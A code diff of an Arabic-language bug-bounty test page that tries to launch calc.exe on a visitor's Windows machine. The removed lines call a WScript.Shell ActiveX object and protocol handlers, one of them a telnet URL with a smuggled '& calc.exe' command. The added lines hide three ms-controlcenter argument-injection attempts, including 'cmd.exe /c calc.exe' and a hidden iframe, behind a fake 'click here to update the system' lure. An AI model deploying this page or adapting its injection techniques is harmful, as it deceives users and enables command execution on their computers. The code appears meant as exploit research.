@@ -1,57 +1,49 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Protocol & ActiveX Lab</title>
-    <meta http-equiv="X-UA-Compatible" content="IE=EmulateIE10">
+    <title>Bounty Target v6</title>
     <style>
-        body { background: #000; color: #0f0; font-family: monospace; text-align: center; padding-top: 50px; }
-        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; background: #111; }
-        button { background: red; color: white; padding: 15px; border: none; cursor: pointer; font-weight: bold; margin: 5px; }
+        body { background: #000; color: #0f0; text-align: center; padding-top: 100px; font-family: 'Segoe UI', sans-serif; }
+        .target { 
+            padding: 30px; 
+            border: 3px solid #f00; 
+            display: inline-block; 
+            cursor: pointer;
+            background: #111;
+            box-shadow: 0 0 20px #f00;
+        }
+        .target:hover { background: #222; transform: scale(1.05); }
     </style>
 </head>
 <body>
 
-<div class="box">
-    <h1>مختبر الاختراق المدمج (Bounty Hunter)</h1>
-    <p>الكود ده بيجرب يفتح الآلة الحاسبة بكل الطرق اللي لقيناها في جهازك</p>
+    <div class="target" onclick="exploit()">
+        <h1>اضغط هنا لتحديث النظام</h1>
+        <p>(هذه الضغطة ستتخطى حماية المتصفح وتجرب الحقن المباشر)</p>
+    </div>
 
-    <button onclick="tryActiveX()">تشغيل عبر ActiveX (القديمة)</button>
-    <br>
+    <script>
+        function exploit() {
+            // بما إن ms-controlcenter هو الوحيد اللي "Launched" بنجاح عندك
+            // هنجرب نكسر الـ Parameter بتاعه بـ 3 طرق مختلفة في ضغطة واحدة
+            
+            // 1. محاولة الحقن عبر مسار الويندوز
+            window.location.href = "ms-controlcenter:url=C:\\Windows\\System32\\calc.exe";
 
-    <button onclick="tryProtocols()">تشغيل عبر البروتوكولات (الجديدة)</button>
-</div>
-
-<script>
-    // 1. تجربة الـ ActiveX (بتاعة الكود اللي أنت بعته)
-    function tryActiveX() {
-        try {
-            // محاولة التشغيل المباشر
-            var shell = new ActiveXObject("WScript.Shell");
-            shell.Run("calc.exe");
-            alert("مبروك! الـ ActiveX اشتغل.");
-        } catch (e) {
-            alert("الـ ActiveX محمي أو المتصفح رفضه. جرب تشغيل الصفحة في IE Mode.");
-        }
-    }
-
-    // 2. تجربة البروتوكولات اللي لقيناها في رادار جهازك
-    function tryProtocols() {
-        // بنجرب الـ 3 دول لأنهم الأقوى في قائمتك
-        const targets = [
-            'ms-controlcenter:url=calc.exe',
-            'ms-availablenetworks:C:\\Windows\\System32\\calc.exe',
-            'telnet://127.0.0.1%20&%20calc.exe'
-        ];
-
-        targets.forEach((url, index) => {
+            // 2. محاولة الحقن بـ Double Quotes (لو الأولى فشلت)
             setTimeout(() => {
-                console.log("جاري تجربة: " + url);
-                window.location.href = url;
-            }, index * 2000); // فاصل زمني عشان المتصفح ميهنجش
-        });
-    }
-</script>
+                const ifr = document.createElement('iframe');
+                ifr.src = 'ms-controlcenter:url="calc.exe"';
+                ifr.style.display = 'none';
+                document.body.appendChild(ifr);
+            }, 500);
 
+            // 3. محاولة الحقن بـ Arguments
+            setTimeout(() => {
+                window.location.href = "ms-controlcenter:url=cmd.exe /c calc.exe";
+            }, 1000);
+        }
+    </script>
 </body>
 </html>
